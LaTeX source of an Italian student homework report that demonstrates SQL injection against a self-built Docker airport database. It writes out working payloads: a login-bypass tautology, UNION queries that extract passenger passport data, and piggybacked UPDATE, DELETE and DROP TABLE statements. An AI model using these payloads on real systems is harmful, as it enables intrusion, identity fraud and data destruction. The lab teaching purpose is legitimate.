@@ -1,0 +1,328 @@
+\documentclass{article}
+\usepackage[utf8]{inputenc}
+% Language setting
+\usepackage[italian]{babel}
+
+% Set page size and margins
+\usepackage[letterpaper,top=2cm,bottom=2cm,left=3cm,right=3cm,marginparwidth=1.75cm]{geometry}
+
+% Useful package
+\usepackage{float} 
+\usepackage{amsmath}
+\usepackage{graphicx}
+\usepackage{subcaption}
+\usepackage[colorlinks=true, allcolors=blue]{hyperref}
+\usepackage[
+backend=biber,
+style=alphabetic,
+sorting=ynt
+]{biblatex}
+\usepackage{fancyhdr}
+\usepackage{lipsum} 
+
+\usepackage{listings} % per codice
+\usepackage{xcolor}
+
+% Definizione linguaggio SQL
+\lstdefinelanguage{SQL}{
+  keywords={SELECT, FROM, WHERE, AND, OR, NOT, NULL, LIKE, IN, IS, 
+            UPDATE, DELETE, INSERT, INTO, VALUES, CREATE, DROP, TABLE, 
+            ALTER, ADD, JOIN, INNER, LEFT, RIGHT, FULL, ON, AS, DISTINCT, 
+            ORDER, BY, GROUP, HAVING, UNION, ALL, LIMIT, OFFSET, DATABASE},
+  sensitive=false,
+  morecomment=[l]{--},       % commento singola riga
+  morecomment=[s]{/*}{*/},   % commento multi riga
+  morestring=[b]',           % stringhe con apici singoli
+  morestring=[b]"            % stringhe con apici doppi
+}
+
+\lstset{
+  language=SQL,
+  basicstyle=\ttfamily\footnotesize,
+  keywordstyle=\color{blue}\bfseries,
+  stringstyle={},            % <-- niente colore stringhe
+  commentstyle=\color{green!50!black}\itshape,
+  breaklines=true,
+  frame=single,
+  backgroundcolor=\color{gray!10},
+  columns=fullflexible,
+  keepspaces=true,
+  showstringspaces=false
+}
+
+
+
+\pagestyle{fancy}
+\fancyhf{} 
+
+\addbibresource{sample.bib}
+\lhead{\textbf{Homework SQL Injection}}
+\fancyfoot[C]{\thepage}
+
+
+\begin{document}
+
+\begin{figure}
+    \includegraphics[width=0.45\linewidth]{img/logo.png}
+\end{figure}
+
+\title{
+  \textbf{Homework SQL Injection} \\
+  \vspace{1cm}
+  \large{Progetto per il corso Sicurezza - A.A. 2024/2025} \\
+  \vspace{0.5cm}
+  \large{Docente: Emiliano Casalicchio} \\
+  \vspace{0.5cm}
+  \large \today\\[24pt]
+    
+  \large{Cola Valerio \texttt{cola.2060062@studenti.uniroma1.it}}\\
+  \large{Cerboni Federico \texttt{cerboni.2006100@studenti.uniroma1.it}} 
+}
+
+%\author{Cola Valerio \\ cola.2060062@studenti.uniroma1.it \and Cerboni Federico \\ cerboni.206100@studenti.uniroma1.it}
+\date{}
+\maketitle
+
+
+\newpage    
+
+\tableofcontents
+
+\newpage
+
+% Qui inizia il contenuto del documento
+\section{Introduzione}
+Il progetto si incentra sull'effettuare un attacco SQLi al Database di un aeroporto. \\
+In un caso reale i dati dei voli sono gestiti da sistemi centrali Departure Control System e Air Traffic Management grazie ai quali ogni aereoporto o compagnia aerea può accedere solo alla porzione di database di interesse. \\
+Per i fini dell'homework i controlli di autenticazione e autorizzazione di questi sistemi sarà minima e perciò non realistica.
+
+Per simulare l'ambiente da attaccare abbiamo utilizzato Docker Container sviluppando un piccolo database MySQL 8.0 e una pagina \href{https://www.php.net/manual/en/}{PHP} per l'autenticazione.
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.9\textwidth]{img/db.png}
+    \caption{Struttura del Database}
+\end{figure}
+
+\subsection{Accesso}
+L'applicazione web esegue una query che restituirà in output ID, Username e Email dell'Utente che ha inserito correttamente la combinazione di Username e Password. 
+
+\begin{figure}[h]
+    \centering
+    \begin{minipage}{0.45\textwidth}
+        \centering
+        \includegraphics[width=\linewidth]{img/accesso.png}
+        \caption{Esempio di accesso}
+    \end{minipage}
+    \hfill
+    \begin{minipage}{0.45\textwidth}
+        \centering
+        \includegraphics[width=\linewidth]{img/risposta_accesso.png}
+    \end{minipage}
+\end{figure}
+
+
+\subsection{Vulnerabilità}
+La seguente query è vulnerabile a SQL Injection poichè gli input utente non sono parametrizzati e permette di inserire caratteri speciali. \\
+\begin{lstlisting}[language=SQL]
+    $sql = "SELECT * FROM users WHERE username = '$username' AND password = '$password'";
+\end{lstlisting}
+Ciò permette di testare un insieme di SQLi combinati per compromettere le tre proprietà CIA. 
+La simulazione sarà suddivisa in 3 fasi:
+\begin{itemize}
+    \item Confidentiality, dimostriamo di poter leggere dati bypassando l'autenticazione: L'attaccante utilizza una Tautologia e l'information schema come vettori di attacco per comprendere la struttura del Database. La mancanza di query parametrizzate e un'autenticazione forte rendono possibile l'SQL Injection.
+    \item Integrity, esfiltrazione e modifica di dati sensibili: Attraverso query con commenti a fine riga e PiggyBacked è possibile entrare in possesso di dati sensibili presenti nelle tabelle e modificarli in base ai propri scopi malevoli. L'integrità dovrebbe assicurare che i dati siano corretti, coerenti e non alterati mediante ad esempio trigger, vincoli o sistemi di rilevamento di modifiche sospette che possano bloccare l'attività dell'utente malevolo e recuperare i dati compromessi con backup.
+    \item Availability, rimozione di tabelle e record attraverso l’errore sui vincoli di foreign key: Iniettando query PiggyBacked è possibile modificare ed eliminare dati violando la disponibilità. La quale deve garantire che i dati siano sempre accessibili.
+\end{itemize}
+
+\section{Simulazione SQL Injection}
+Ponendo di impersonificare un attaccante che non ha alcuna conoscenza della struttura e funzionamento del database, andiamo innanzitutto a verificarne la vulnerabilità.
+Per fare questo, andremo ad inserire dei caratteri speciali nella casella di inserimento del nome utente e, se l'input non viene filtrato correttamente, questi caratteri ci permetteranno di manipolare l'output dell'applicazione Web.
+Inserendo il carattere ' seguito da uno spazio, andremo a troncare la stringa di testo dell'istruzione vulnerabile di elaborazione dell'input utente, ed andando a concatenare un nuovo comando che il DBMS andrà ad eseguire.
+Per evitare che la nuova istruzione vada in conflitto con l'eventuale controllo della password, inseriamo alla fine i caratteri -- seguito da uno spazio. In questo modo il DBMS interpreterà il resto della riga come un commento.
+
+
+\subsection{Violazione Confidentiality}
+Testiamo questa vulnerabilità con una Tautologia, un istruzione condizionale che risolve volutamente una condizione sempre vera, in modo da rendere sempre vere le condizioni della clausola WHERE, bypassando in questo caso il controllo della password.
+
+Inviamo la seguente query che ci permette di ottenere l'intera tabella contenente i dati dei nomi utente: \\
+Supponiamo che vengano inseriti:
+\begin{itemize}
+    \item username = "' OR '1'='1' -- " 
+    \item password = " "
+\end{itemize}
+
+La query diventa: \\
+\begin{lstlisting}[language=SQL]
+    SELECT * FROM users WHERE username = '' OR '1'='1' -- ' AND password = '';
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/tautologia.png}
+\end{figure}
+
+Se il database risponde correttamente, significa che esiste la vulnerabilità nel controllo del nome utente e password, e possiamo usarla a nostro vantaggio, ad esempio ottenendo l'accesso senza conoscere la password.
+\begin{lstlisting}[language=SQL]
+    admin' -- 
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/risposta_accesso.png}
+\end{figure}
+
+\subsection{Esfiltrazione e Violazione Integrity}
+Iniettando specifiche richieste al DBMS mediante query Union con commento a fine riga, possiamo ottenere informazioni utili per ricostruire la struttura del Database. 
+
+Questa query ci permette di ottenere i nomi di ogni singola tabella interrogando la tabella information\_schema, che contiene tutti i metadati del database. 
+Per un attaccante, questo schema è una miniera d’oro perché:
+\begin{itemize}
+  \item Rende il database auto-documentato: anche senza conoscere la struttura, si può ricostruire con precisione tutte le tabelle, colonne e relazioni.
+  \item Elimina l’incertezza: l’attaccante non deve andare a tentativi per indovinare i nomi delle tabelle o dei campi.
+\end{itemize}
+
+Questo attacco mostra un altra vulnerabilità del server: non ci sono adeguate misure di gestione dei permessi per l'accesso a determinati dati sensibili. \\
+\begin{lstlisting}[language=SQL]
+    ' UNION SELECT NULL, table_name, NULL, NULL FROM information_schema.tables -- 
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.6\textwidth]{img/union1.png}
+\end{figure}
+
+\newpage
+Utilizzando la clausola WHERE possiamo filtrare l'output con solo le tabelle di nostro interesse. \\
+\begin{lstlisting}[language=SQL]
+    ' UNION SELECT NULL, table_name, NULL, NULL FROM information_schema.tables WHERE table_schema=database() -- 
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/union2.png}
+\end{figure}
+
+
+Adesso che abbiamo il quadro generale sulla struttura del database e sulla localizzazione dei dati sensibili, possiamo ipotizzare uno scenario di attacco verosimile.
+Un'attaccante cerca di effettuare una sostituzione di persona per ottenere illecitamente un biglietto aereo.
+ 
+Con questa query otteniamo i nomi delle colonne della tabella flights contenente tutti i voli, biglietti e passeggeri. \\
+\begin{lstlisting}[language=SQL]
+    ' UNION SELECT NULL, column_name, NULL, NULL FROM information_schema.columns WHERE table_name='flights' -- 
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/union3.png}
+\end{figure}
+
+Notiamo che gli aeroporti di partenza e arrivo hanno come attributo rispettivamente departure\_airport\_id e arrival\_airport\_id, potrebbero essere chiavi esterne. L'attaccante non è a conoscenza delle relazioni tra tabelle, ma può intuire che gli id si riferiscano alla tabella Airports. Proviamo a estrarre partenza e arrivo insieme al volo mediante join. \\
+Nota: Il terzo NULL è necessario perchè è il valore che varrà inserito nel campo password. La tabella user ha 4 colonne dove verranno inseriti rispettivamente: id = f.flight\_id, username = da.name, password = NULL, email = aa.name. Il campo password non verrà restituito in chiaro quindi è necessario inserirci NULL. \\
+\begin{lstlisting}[language=SQL]
+    ' UNION SELECT f.flight_id, da.name, NULL, aa.name FROM flights f JOIN airports da ON f.departure_airport_id = da.airport_id JOIN airports aa ON f.arrival_airport_id = aa.airport_id; -- 
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/union4.png}
+\end{figure}
+
+Poniamo di voler partire da Heathrow e arrivare a Fiumicino, notiamo che il volo disponibile ha id=3 quindi stampiamo i dettagli per poter individuare un possibile biglietto da manomettere. In particolare utilizziamo i join per poter ottenre i dati dei passeggeri che hanno acquistato i biglietti per quel volo. \\
+Nota: Usiamo il comando CONCAT() per unire i valori di più colonne in un’unica stringa. Questo passaggio è necessario perché la pagina web è in grado di restituire soltanto tre colonne/parametri e, senza concatenazione, perderemmo informazioni. \\
+\begin{lstlisting}[language=SQL]
+    ' UNION SELECT NULL, CONCAT(p.passenger_id , ' | ', p.first_name , ' | ', p.last_name , ' | ', p.passport_number , ' | ', p.nationality, ' | ', b.seat_number, b.booking_date ), NULL, NULL FROM bookings b JOIN passengers p ON b.passenger_id = p.passenger_id WHERE b.flight_id = 3 -- 
+\end{lstlisting}
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/union5.png}
+\end{figure}
+In questo modo l'attaccante ha tutte le informazioni necessarie per potersi sostituire al passeggero con id=3 compromettendo l'integrità del database.
+
+Sostiuiamo i dati della tabella passengers utilizzando una query BiggyBacked, sfruttando la capacità del DBMS di eseguire diverse query in un unica riga di codice. 
+Un attacco di questo tipo non è garantito in tutti i casi poichè dipende da come è stata progettata l'applicazione PHP.\\
+In questo caso l'invio della query è gestito con mysqli::multi\_query() che rende l’applicazione vulnerabile.
+\begin{lstlisting}[language=SQL]
+    ' ; UPDATE passengers SET first_name = 'Dan', last_name = 'Cooper', passport_number = "Z87326189", nationality = 'USA' WHERE passenger_id=3; -- 
+\end{lstlisting}
+
+Nonostante il sito restituisca l'errore "Nessun utente trovato con quelle credenziali", il comando concatenato dovrebbere essere stato iniettato comunque. Verifichiamo che la modifica sia andata a buon fine.
+\begin{lstlisting}[language=SQL]
+    ' UNION SELECT NULL, CONCAT(passenger_id , ' | ', first_name , ' | ', last_name , ' | ', passport_number , ' | ', nationality), NULL, NULL FROM passengers WHERE passenger_id = 3 -- 
+\end{lstlisting}
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/modifica.png}
+\end{figure}
+
+\subsection{Violazione Availability}
+Violiamo la disponibilità del database attraverso varie query PiggyBacked e verifichiamo lo stato delle tabelle mediante:
+\begin{lstlisting}[language=SQL]
+    ' UNION SELECT null, parametro\_noto, null, null FROM tabella -- .
+\end{lstlisting}
+
+Non è possibile verificare lo stato di una tabella con " ' ; SHOW TABLES; -- " poichè la pagina web restituisce solo 3 parametri.
+
+
+Eliminiamo l'utente con chiave "id=1" dalla tabella users, in questo caso l'utente "admin": \\
+\begin{lstlisting}[language=SQL]
+    ' ; DELETE FROM users WHERE id=1; -- 
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/rimozione_admin.png}
+\end{figure}
+
+Rimozione di un intera tabella dal database: \\
+\begin{lstlisting}[language=SQL]
+    ' ; DROP TABLE airports; -- 
+\end{lstlisting}
+
+Notiamo che restituisce:
+\begin{verbatim}
+Fatal error: Uncaught mysqli_sql_exception: 
+Cannot drop table 'airports' referenced by a foreign key constraint 'flights_ibfk_3' 
+on table 'flights'. in /var/www/html/index.php:31 
+Stack trace: 
+#0 /var/www/html/index.php(31): mysqli->next_result() 
+#1 {main} thrown in /var/www/html/index.php on line 31
+\end{verbatim}
+Questo errore conferisce un'ulteriore conferma all'attacante che una o più colonne della tabella flights puntano alla tabella airports, esiste quindi il vincolo flights\_ibfk\_3 di foreign key quindi il campo departure\_airport\_id di flights.\\
+MySQL impedisce l'eliminazione di tabelle padre legate da vincoli per evitare di creare riferimenti orfani nella tabella figlia.
+
+Per rimuovere il vincolo eseguiamo:
+\begin{lstlisting}[language=SQL]
+  '; ALTER TABLE flights DROP FOREIGN KEY flights_ibfk_3; --
+\end{lstlisting}
+
+Restituisce lo stesso errore ma con flights\_ibfk\_4, si riferisce alla chiave esterna arrival\_airport\_id. 
+\begin{lstlisting}[language=SQL]
+  '; ALTER TABLE flights DROP FOREIGN KEY flights_ibfk_4; --  
+\end{lstlisting}
+
+Successivamente rimuoviamo e verifichiamo che sia stata eliminata:
+\begin{lstlisting}[language=SQL]
+  '; DROP TABLE airports; -- 
+\end{lstlisting}
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/rimozione_airports.png}
+\end{figure}
+
+Inserimento nuovi record: \\
+\begin{lstlisting}[language=SQL]
+    ' ; INSERT INTO users (Username, Password, Email) VALUES ('Dan', 'Cooper', 'dan.cooper@gmail.com') -- 
+\end{lstlisting}
+Verifichiamo inserendo la Tautologia utilizzata precedentemente: 
+
+\begin{figure}[h!]
+  \centering
+  \includegraphics[width=0.7\textwidth]{img/inserimento_user.png}
+\end{figure}
+
+% Bibliografia
+\printbibliography
+
+\end{document}
